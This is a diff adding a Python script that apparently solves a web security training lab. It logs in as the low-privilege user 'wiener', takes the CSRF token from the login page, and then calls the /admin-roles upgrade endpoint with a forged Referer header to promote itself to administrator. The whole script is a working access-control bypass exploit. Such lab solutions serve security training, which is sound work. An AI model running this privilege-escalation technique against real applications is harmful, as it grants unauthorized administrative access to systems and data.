@@ -1,0 +1,29 @@
+import re
+import requests
+
+base_url = input("Enter the lab URL: ").strip().rstrip("/")
+
+
+def get_csrf(html):
+    match = re.search(r'name=["\']?csrf["\']?[^>]*value=["\']([^"\']+)["\']', html) or \
+            re.search(r'value=["\']([^"\']+)["\'][^>]*name=["\']?csrf["\']?', html)
+    return match.group(1) if match else None
+
+
+session = requests.Session()
+
+
+page = session.get(f"{base_url}/login", timeout=30)
+data = {'username': 'wiener', 'password': 'peter'}
+token = get_csrf(page.text)
+if token:
+    data['csrf'] = token
+login = session.post(f"{base_url}/login", data=data, allow_redirects=False, timeout=30)
+print(f"[*] Login status: {login.status_code}")
+
+r = session.get(f"{base_url}/admin-roles",
+                params={'username': 'wiener', 'action': 'upgrade'},
+                headers={'Referer': f"{base_url}/admin"},
+                allow_redirects=False, timeout=30)
+print(f"[*] Promote status: {r.status_code}")
+print("[*] Check the lab banner to confirm it is solved.")
